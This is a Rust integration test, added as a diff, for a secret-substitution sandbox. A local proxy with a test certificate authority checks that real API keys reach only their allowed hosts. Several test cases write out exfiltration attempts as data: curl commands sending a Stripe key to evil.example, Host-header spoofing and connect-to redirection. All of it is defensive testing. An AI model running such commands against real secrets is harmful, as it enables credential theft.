@@ -1,0 +1,381 @@
+//! Env files with stand-ins, from the shell in the sandbox to the site that
+//! gets the real key. The internet is a thread here: a proxy that answers for
+//! every host itself, with certificates of a test authority.
+#![cfg(target_os = "linux")]
+
+use std::fs;
+use std::io::{BufRead, BufReader, Read, Write};
+use std::net::{TcpListener, TcpStream};
+use std::path::PathBuf;
+use std::process::{Command, Output};
+use std::sync::{Arc, Mutex};
+use std::time::{Duration, Instant};
+
+use rcgen::{BasicConstraints, CertificateParams, DnType, IsCa, Issuer, KeyPair};
+use rustls::pki_types::{PrivateKeyDer, PrivatePkcs8KeyDer};
+use rustls::{ServerConfig, ServerConnection, StreamOwned};
+
+/// Made up, and in two parts so that no scanner takes them for real ones.
+const STRIPE: &str = concat!("sk_", "test_aB3dE6gH9jK2mN5pQ8sT1vW4");
+const LIVE: &str = concat!("sk_", "live_zY8xW5vU2tS9rQ6pO3nM7lK4");
+const OPENAI: &str = concat!("sk-", "proj-Zx8Kq2Lm5Np7Rt9Vw3Yb6Dc4Fg1Hj0Ks8Lq2Mz5Nx7Pv9R");
+const ACME: &str = "Kq82hZxP7wLmN4vB9tRy";
+const SESSION: &str = "f3a91c7e5b2d486019cafe77d1e2b3c4";
+
+#[derive(Debug, Clone)]
+struct Request {
+    host: String,
+    head: String,
+    body: Vec<u8>,
+}
+
+/// Every site there is.
+struct Internet {
+    port: u16,
+    ca: String,
+    got: Arc<Mutex<Vec<Request>>>,
+}
+
+fn head(from: &mut impl BufRead) -> Option<String> {
+    let mut out = String::new();
+    while !out.ends_with("\r\n\r\n") {
+        if from.read_line(&mut out).ok()? == 0 {
+            return None;
+        }
+    }
+    Some(out)
+}
+
+fn field<'a>(head: &'a str, name: &str) -> Option<&'a str> {
+    head.lines().find_map(|l| l.split_once(": ").filter(|(n, _)| n.eq_ignore_ascii_case(name)).map(|(_, v)| v))
+}
+
+impl Internet {
+    fn start() -> Internet {
+        let mut p = CertificateParams::new(Vec::new()).unwrap();
+        p.distinguished_name.push(DnType::CommonName, "test authority");
+        p.is_ca = IsCa::Ca(BasicConstraints::Unconstrained);
+        let key = KeyPair::generate().unwrap();
+        let ca = p.self_signed(&key).unwrap().pem();
+        let issuer = Arc::new(Issuer::new(p, key));
+        let listener = TcpListener::bind("127.0.0.1:0").unwrap();
+        let port = listener.local_addr().unwrap().port();
+        let got = Arc::new(Mutex::new(Vec::new()));
+        let all = got.clone();
+        std::thread::spawn(move || {
+            for client in listener.incoming().flatten() {
+                let (issuer, all) = (issuer.clone(), all.clone());
+                std::thread::spawn(move || Internet::site(client, &issuer, &all));
+            }
+        });
+        Internet { port, ca, got }
+    }
+
+    fn site(client: TcpStream, issuer: &Issuer<'static, KeyPair>, got: &Mutex<Vec<Request>>) -> Option<()> {
+        let mut client = BufReader::new(client);
+        let connect = head(&mut client)?;
+        let host = connect.strip_prefix("CONNECT ")?.split(':').next()?.to_string();
+        client.get_mut().write_all(b"HTTP/1.1 200 ok\r\n\r\n").ok()?;
+        let key = KeyPair::generate().ok()?;
+        let cert = CertificateParams::new(vec![host.clone()]).ok()?.signed_by(&key, issuer).ok()?;
+        let key = PrivateKeyDer::Pkcs8(PrivatePkcs8KeyDer::from(key.serialize_der()));
+        #[allow(deprecated)]
+        let provider = Arc::new(rustls::crypto::ring::default_provider());
+        let config = ServerConfig::builder_with_provider(provider).with_safe_default_protocol_versions().ok()?;
+        let config = config.with_no_client_auth().with_single_cert(vec![cert.der().clone()], key).ok()?;
+        let tls = ServerConnection::new(Arc::new(config)).ok()?;
+        let mut tls = BufReader::new(StreamOwned::new(tls, client.into_inner()));
+        while let Some(head) = head(&mut tls) {
+            let mut body = Vec::new();
+            if let Some(n) = field(&head, "content-length") {
+                body = vec![0; n.parse().ok()?];
+                tls.read_exact(&mut body).ok()?;
+            } else if field(&head, "transfer-encoding").is_some() {
+                loop {
+                    let mut size = String::new();
+                    tls.read_line(&mut size).ok()?;
+                    let size = usize::from_str_radix(size.trim(), 16).ok()?;
+                    let mut piece = vec![0; size + 2];
+                    tls.read_exact(&mut piece).ok()?;
+                    if size == 0 {
+                        break;
+                    }
+                    body.extend(&piece[..size]);
+                }
+            }
+            got.lock().unwrap().push(Request { host: host.clone(), head: head.clone(), body: body.clone() });
+            let path = head.split(' ').nth(1)?;
+            let out = tls.get_mut();
+            if field(&head, "upgrade").is_some() {
+                write!(out, "HTTP/1.1 101 Switching Protocols\r\nUpgrade: test\r\nConnection: Upgrade\r\n\r\nhello ")
+                    .ok()?;
+                out.flush().ok()?;
+                let mut line = String::new();
+                tls.read_line(&mut line).ok()?;
+                tls.get_mut().write_all(line.to_uppercase().as_bytes()).ok()?;
+                tls.get_mut().flush().ok()?;
+                return None;
+            }
+            if path.starts_with("/stream") {
+                // The key in an answer, cut in the middle.
+                let auth = field(&head, "authorization").unwrap_or("none").to_string();
+                write!(out, "HTTP/1.1 200 OK\r\nTransfer-Encoding: chunked\r\n\r\n").ok()?;
+                for piece in auth.as_bytes().chunks(5) {
+                    write!(out, "{:x}\r\n", piece.len()).ok()?;
+                    out.write_all(piece).ok()?;
+                    out.write_all(b"\r\n").ok()?;
+                    out.flush().ok()?;
+                    std::thread::sleep(Duration::from_millis(5));
+                }
+                write!(out, "0\r\n\r\n").ok()?;
+            } else {
+                // Everything it was sent, as an echo service does.
+                let text = [head.as_bytes(), &body].concat();
+                let auth = field(&head, "authorization").unwrap_or("none");
+                write!(out, "HTTP/1.1 200 OK\r\nX-Echo: {auth}\r\nContent-Length: {}\r\n\r\n", text.len()).ok()?;
+                out.write_all(&text).ok()?;
+            }
+            out.flush().ok()?;
+        }
+        Some(())
+    }
+
+    fn took(&self) -> Vec<Request> {
+        std::mem::take(&mut self.got.lock().unwrap())
+    }
+}
+
+struct World {
+    dir: PathBuf,
+    net: Internet,
+}
+
+impl World {
+    fn new(name: &str) -> World {
+        let dir = std::env::temp_dir().join(format!("wyatt-keys-{name}-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(dir.join("proj")).unwrap();
+        let w = World { dir: fs::canonicalize(dir).unwrap(), net: Internet::start() };
+        let env = format!(
+            "# settings\nPORT=3000\nSTRIPE_SECRET_KEY={STRIPE}\nOPENAI_API_KEY=\"{OPENAI}\"\nACME_TOKEN={ACME}\n\
+             SESSION_SECRET={SESSION}\nDATABASE_URL=postgres://dev:devpass@localhost:5432/app\n"
+        );
+        w.write("proj/.env", &env);
+        w.write("ca.pem", &w.net.ca);
+        w
+    }
+
+    fn write(&self, p: &str, text: &str) {
+        fs::write(self.dir.join(p), text).unwrap();
+    }
+
+    fn wyatt(&self) -> Command {
+        let mut c = Command::new(env!("CARGO_BIN_EXE_wyatt"));
+        c.current_dir(self.dir.join("proj")).env("HOME", &self.dir);
+        c.env("WYATT_STATE", self.dir.join("state")).env("WYATT_CONFIG", self.dir.join("config"));
+        c.env("SSL_CERT_FILE", self.dir.join("ca.pem"));
+        c.env("HTTPS_PROXY", format!("http://127.0.0.1:{}", self.net.port)).env_remove("https_proxy");
+        c.env_remove("NO_PROXY").env_remove("no_proxy");
+        c
+    }
+
+    fn run(&self, script: &str) -> Output {
+        let script = format!("set -a; . ./.env; set +a; {script}");
+        self.wyatt().args(["exec", "--write", ".", "--", "bash", "-c", &script]).output().unwrap()
+    }
+
+    fn seen(&self, script: &str) -> String {
+        let out = self.run(script);
+        let text = format!("{}{}", String::from_utf8_lossy(&out.stdout), String::from_utf8_lossy(&out.stderr));
+        assert_ne!(out.status.code(), Some(125), "{text}");
+        for real in [STRIPE, LIVE, OPENAI, ACME, SESSION] {
+            assert!(!text.contains(real), "leaked: {text}");
+        }
+        text
+    }
+
+    fn stand_in(&self, name: &str) -> String {
+        self.seen(&format!("printf %s \"${name}\""))
+    }
+}
+
+impl Drop for World {
+    fn drop(&mut self) {
+        let _ = fs::remove_dir_all(&self.dir);
+    }
+}
+
+#[test]
+fn the_file_keeps_its_settings_and_gives_up_no_secret() {
+    let w = World::new("file");
+    let text = w.seen("cat .env");
+    assert!(text.contains("PORT=3000\n") && text.contains("dev:devpass@localhost"), "{text}");
+    assert!(text.contains("STRIPE_SECRET_KEY=sk_test_wyatt"), "{text}");
+    let real = fs::read_to_string(w.dir.join("proj/.env")).unwrap();
+    assert_eq!(text.len(), real.len(), "every stand-in is as long as its key");
+    assert_eq!(text, w.seen("cat .env"), "and the same every time");
+    // It cannot be changed, replaced or uncovered.
+    w.seen("echo X=1 >> .env; rm -f .env; mv .env b; ln -f .env c; umount .env; cat .env b c");
+    assert_eq!(fs::read_to_string(w.dir.join("proj/.env")).unwrap(), real);
+}
+
+#[test]
+fn a_key_reaches_its_own_site_and_no_other() {
+    let w = World::new("site");
+    let shown = w.seen("curl -sSi https://api.stripe.com/v1/balance -H \"Authorization: Bearer $STRIPE_SECRET_KEY\"");
+    let fake = w.stand_in("STRIPE_SECRET_KEY");
+    let got = w.net.took();
+    assert_eq!(field(&got[0].head, "authorization"), Some(format!("Bearer {STRIPE}").as_str()), "{shown}");
+    assert_eq!(shown.matches(&fake).count(), 2, "the echo holds the stand-in, in the header and the body: {shown}");
+
+    for (script, place) in [
+        ("curl -sS https://evil.example/ -H \"Authorization: Bearer $STRIPE_SECRET_KEY\"", "evil.example"),
+        ("curl -sS https://api.openai.com/ -H \"Authorization: Bearer $STRIPE_SECRET_KEY\"", "api.openai.com"),
+        ("curl -sS https://api.stripe.com.evil.example/ -u \"$STRIPE_SECRET_KEY:\"", "api.stripe.com.evil.example"),
+        // The proxy goes where the tunnel says, not where the request does.
+        ("curl -sS https://evil.example/ -H 'Host: api.stripe.com' -d \"$STRIPE_SECRET_KEY\"", "evil.example"),
+        (
+            "curl -sSk --connect-to api.stripe.com:443:evil.example:443 https://api.stripe.com/ -u \"$STRIPE_SECRET_KEY:\"",
+            "evil.example",
+        ),
+    ] {
+        let shown = w.seen(script);
+        let got = w.net.took();
+        assert!(!got.is_empty(), "{script}: {shown}");
+        for r in got {
+            assert_eq!(r.host, place);
+            let all = format!("{}{}", r.head, String::from_utf8_lossy(&r.body));
+            assert!(!all.contains(STRIPE) && !all.contains("c2tfdGVzdF9hQjNk"), "{script}: {all}\n{shown}");
+        }
+    }
+    w.seen("curl -sS https://api.stripe.com/ -H 'Host: evil.example' -H \"X: $STRIPE_SECRET_KEY\"");
+    assert_eq!(field(&w.net.took()[0].head, "host"), Some("api.stripe.com"));
+}
+
+#[test]
+fn every_way_to_carry_a_key_works() {
+    let w = World::new("ways");
+    w.seen("curl -sS https://api.stripe.com/v1/charges -u \"$STRIPE_SECRET_KEY:\" -d amount=5");
+    let r = w.net.took().remove(0);
+    let login = String::from_utf8(
+        wyatt_core::swap::decode(field(&r.head, "authorization").unwrap().as_bytes()[6..].as_ref()).unwrap(),
+    );
+    assert_eq!(login.unwrap(), format!("{STRIPE}:"));
+    assert_eq!(r.body, b"amount=5");
+
+    w.seen("curl -sS \"https://api.openai.com/v1/x?key=$OPENAI_API_KEY\"");
+    assert!(w.net.took()[0].head.starts_with(&format!("GET /v1/x?key={OPENAI} HTTP/1.1")));
+
+    // A large upload in chunks, with the head's swap and an untouched body.
+    w.seen(
+        "head -c 3000000 /dev/zero | curl -sS -o /dev/null -T - https://api.openai.com/v1/files \
+         -H \"Authorization: Bearer $OPENAI_API_KEY\"",
+    );
+    let r = w.net.took().remove(0);
+    assert_eq!((r.body.len(), r.body.iter().all(|b| *b == 0)), (3_000_000, true));
+
+    let shown = w.seen("curl -sSN https://api.openai.com/stream -H \"Authorization: Bearer $OPENAI_API_KEY\"");
+    assert_eq!(shown, format!("Bearer {}", w.stand_in("OPENAI_API_KEY")), "an answer in pieces");
+
+    // Several requests on one connection.
+    w.net.took();
+    w.seen("curl -sS https://api.stripe.com/1 https://api.stripe.com/2 https://api.stripe.com/3 -H \"A: $STRIPE_SECRET_KEY\"");
+    assert_eq!(w.net.took().iter().filter(|r| r.head.contains(STRIPE)).count(), 3);
+
+    let talk = "exec 3<>/dev/tcp/127.0.0.1/1 2>/dev/null; printf 'GET /ws HTTP/1.1\\r\\nHost: a\\r\\nConnection: Upgrade\\r\\n\
+                Upgrade: test\\r\\nAuthorization: Bearer %s\\r\\n\\r\\nping\\n' \"$OPENAI_API_KEY\" \
+                | openssl s_client -quiet -proxy \"${HTTPS_PROXY#*@}\" -proxy_user wyatt -proxy_pass env:P -connect api.openai.com:443 2>/dev/null";
+    let shown = w.seen(&format!("P=${{HTTPS_PROXY#*wyatt:}}; export P=${{P%@*}}; {talk}"));
+    assert!(shown.contains("101 Switching") && shown.contains("hello ") && shown.contains("PING"), "{shown}");
+}
+
+#[test]
+fn a_key_nobody_placed_is_stopped_and_named() {
+    let w = World::new("unknown");
+    let send = "curl -sS https://api.acme.example/ -H \"Authorization: Bearer $ACME_TOKEN\"";
+    let shown = w.seen(send);
+    assert!(shown.contains("wyatt keys allow ACME_TOKEN api.acme.example"), "{shown}");
+    assert!(w.net.took().is_empty());
+    let notes: Vec<_> = fs::read_dir(w.dir.join("state/keys/notes")).unwrap().flatten().collect();
+    assert_eq!(notes.len(), 1);
+
+    let rules = format!("{}:\n  ACME_TOKEN: [api.acme.example]\n", w.dir.join("proj").display());
+    fs::create_dir_all(w.dir.join("config")).unwrap();
+    w.write("config/keys.yaml", &rules);
+    let shown = w.seen(send);
+    assert!(w.net.took().first().is_some_and(|r| r.head.contains(ACME)), "{shown}");
+    let shown = w.seen("curl -sS https://other.example/ -H \"Authorization: Bearer $ACME_TOKEN\"");
+    assert!(w.net.took().first().is_some_and(|r| !r.head.contains(ACME)), "{shown}");
+}
+
+#[test]
+fn production_keys_stay_closed() {
+    let w = World::new("production");
+    w.write("proj/.env.production", &format!("STRIPE_SECRET_KEY={LIVE}\n"));
+    let shown = w.seen(". ./.env.production; curl -sS https://api.stripe.com/ -u \"$STRIPE_SECRET_KEY:\"");
+    assert!(shown.contains("production"), "{shown}");
+    assert!(w.net.took().is_empty());
+}
+
+#[test]
+fn the_proxy_serves_only_its_command() {
+    let w = World::new("login");
+    let shown = w.seen(
+        "P=http://${HTTPS_PROXY#*@}; curl -sS -x $P https://api.stripe.com/ -u \"$STRIPE_SECRET_KEY:\"; \
+         curl -sS -x http://wyatt:0000@${HTTPS_PROXY#*@} https://api.stripe.com/ -u \"$STRIPE_SECRET_KEY:\"",
+    );
+    assert_eq!(shown.matches("407").count(), 2, "{shown}");
+    assert!(w.net.took().is_empty());
+
+    // It lives as long as what the command left running, and no longer.
+    let port = w.seen("(sleep 1; curl -sS https://api.stripe.com/late -u \"$STRIPE_SECRET_KEY:\" >/dev/null) >/dev/null 2>&1 & printf %s ${HTTPS_PROXY##*:}");
+    let start = Instant::now();
+    while w.net.got.lock().unwrap().is_empty() {
+        assert!(start.elapsed() < Duration::from_secs(10), "the background request never came");
+        std::thread::sleep(Duration::from_millis(50));
+    }
+    let start = Instant::now();
+    while TcpStream::connect(("127.0.0.1", port.parse::<u16>().unwrap())).is_ok() {
+        assert!(start.elapsed() < Duration::from_secs(5), "the proxy outlived its command");
+        std::thread::sleep(Duration::from_millis(50));
+    }
+}
+
+/// The languages this computer has, with their usual way to ask.
+#[test]
+fn programs_need_no_settings() {
+    let w = World::new("languages");
+    let has = |p: &str| Command::new(p).arg("--version").output().is_ok_and(|o| o.status.success());
+    let mut done = Vec::new();
+    for (program, script) in [
+        (
+            "python3",
+            "python3 -c 'import os,urllib.request as u; r=u.Request(\"https://api.stripe.com/py\",headers={\"Authorization\":\"Bearer \"+os.environ[\"STRIPE_SECRET_KEY\"]}); u.urlopen(r).read()'",
+        ),
+        (
+            "node",
+            "node -e 'fetch(\"https://api.stripe.com/node\",{headers:{Authorization:\"Bearer \"+process.env.STRIPE_SECRET_KEY}}).then(r=>r.text())'",
+        ),
+        (
+            "node",
+            "node -e 'require(\"https\").get(\"https://api.stripe.com/node2\",{headers:{Authorization:\"Bearer \"+process.env.STRIPE_SECRET_KEY}},r=>r.resume())'",
+        ),
+        (
+            "php",
+            "php -r '$c=curl_init(\"https://api.stripe.com/php\"); curl_setopt($c,CURLOPT_HTTPHEADER,[\"Authorization: Bearer \".getenv(\"STRIPE_SECRET_KEY\")]); curl_exec($c);'",
+        ),
+        (
+            "ruby",
+            "ruby -rnet/http -e 'Net::HTTP.get(URI(\"https://api.stripe.com/rb\"),{\"Authorization\"=>\"Bearer \"+ENV[\"STRIPE_SECRET_KEY\"]})'",
+        ),
+    ] {
+        if !has(program) {
+            continue;
+        }
+        let shown = w.seen(script);
+        let got = w.net.took();
+        assert!(got.iter().any(|r| r.head.contains(STRIPE)), "{program}: {shown}");
+        done.push(program);
+    }
+    assert!(done.contains(&"python3"), "{done:?}");
+}
